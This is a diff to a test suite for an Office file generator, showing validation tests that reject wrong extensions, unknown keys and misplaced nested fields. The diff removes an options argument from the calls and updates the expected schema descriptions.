-    const wrongExtension = await generateManagedOfficeFile(
-      {
-        format: 'csv',
-        filename: 'fruits.txt',
-        title: 'Fruit',
-        rows: [['Fruit']],
-      },
-      { textFilesOnly: false },
-    );
+    const wrongExtension = await generateManagedOfficeFile({
+      format: 'csv',
+      filename: 'fruits.txt',
+      title: 'Fruit',
+      rows: [['Fruit']],
+    });
     expect(wrongExtension).toEqual({
       ok: false,
       code: 'invalid_office_file_request',
@@ -1253,16 +1647,13 @@ describe('existing workbook preservation', () => {
   });
 
   it('still rejects fields no format takes, and bounds and places the keys it reports', async () => {
-    const unknownKey = await generateManagedOfficeFile(
-      {
-        format: 'csv',
-        filename: 'fruits.csv',
-        title: 'Fruit',
-        rows: [['Fruit']],
-        delimiter: ';',
-      },
-      { textFilesOnly: false },
-    );
+    const unknownKey = await generateManagedOfficeFile({
+      format: 'csv',
+      filename: 'fruits.csv',
+      title: 'Fruit',
+      rows: [['Fruit']],
+      delimiter: ';',
+    });
     expect(unknownKey).toEqual({
       ok: false,
       code: 'invalid_office_file_request',
@@ -1270,36 +1661,30 @@ describe('existing workbook preservation', () => {
         'The Office file request is invalid. delimiter does not apply to a csv file: leave it out. A csv file takes format, filename, title and rows.',
     });
 
-    const manyKeys = await generateManagedOfficeFile(
-      {
-        format: 'csv',
-        filename: 'fruits.csv',
-        title: 'Fruit',
-        rows: [['Fruit']],
-        ...Object.fromEntries(
-          ['a', 'b', 'c', 'd', `e${'x'.repeat(80)}`, 'f', 'g'].map((key) => [key, 1]),
-        ),
-      },
-      { textFilesOnly: false },
-    );
+    const manyKeys = await generateManagedOfficeFile({
+      format: 'csv',
+      filename: 'fruits.csv',
+      title: 'Fruit',
+      rows: [['Fruit']],
+      ...Object.fromEntries(
+        ['a', 'b', 'c', 'd', `e${'x'.repeat(80)}`, 'f', 'g'].map((key) => [key, 1]),
+      ),
+    });
     expect(!manyKeys.ok && manyKeys.message).toBe(
       `The Office file request is invalid. a, b, c, d, e${'x'.repeat(39)}... and 2 more do not apply to a csv file: leave them out. A csv file takes format, filename, title and rows.`,
     );
 
-    const nestedKey = await generateManagedOfficeFile(
-      {
-        format: 'docx',
+    const nestedKey = await generateManagedOfficeFile({
+      format: 'docx',
+      filename: 'notes.docx',
+      title: 'Notes',
+      source: {
         filename: 'notes.docx',
-        title: 'Notes',
-        source: {
-          filename: 'notes.docx',
-          sha256: 'a'.repeat(64),
-          replacements: [{ find: 'old', replace: 'new', expectedMatches: 1 }],
-          edits: [{ sheet: 'Sheet1', cell: 'A1', expected: '', value: '' }],
-        },
+        sha256: 'a'.repeat(64),
+        replacements: [{ find: 'old', replace: 'new', expectedMatches: 1 }],
+        edits: [{ sheet: 'Sheet1', cell: 'A1', expected: '', value: '' }],
       },
-      { textFilesOnly: false },
-    );
+    });
     expect(!nestedKey.ok && nestedKey.message).toBe(
       'The Office file request is invalid. source: edits does not belong there: leave it out.',
     );
@@ -1334,21 +1719,18 @@ describe('existing workbook preservation', () => {
       'Send only the fields of the chosen format and leave every other field out',
     );
     expect(properties.rows.description).toMatch(/^CSV only, and required for csv:/);
-    expect(properties.content.description).toMatch(/^DOCX and PDF only\./);
+    expect(properties.content.description).toMatch(/^DOCX, PDF, TXT and MD only\./);
     expect(definition.function.parameters.required).toEqual(['format', 'filename', 'title']);
   });
 
   it('requires a real rendering executor when rendering was requested', async () => {
-    const result = await generateManagedOfficeFile(
-      {
-        format: 'docx',
-        filename: 'render.docx',
-        title: 'Render',
-        content: 'Owned fixture',
-        verify_render: true,
-      },
-      { textFilesOnly: false },
-    );
+    const result = await generateManagedOfficeFile({
+      format: 'docx',
+      filename: 'render.docx',
+      title: 'Render',
+      content: 'Owned fixture',
+      verify_render: true,
+    });
     expect(result).toMatchObject({
       ok: false,
       message: expect.stringMatching(/Rendering verification requires/),
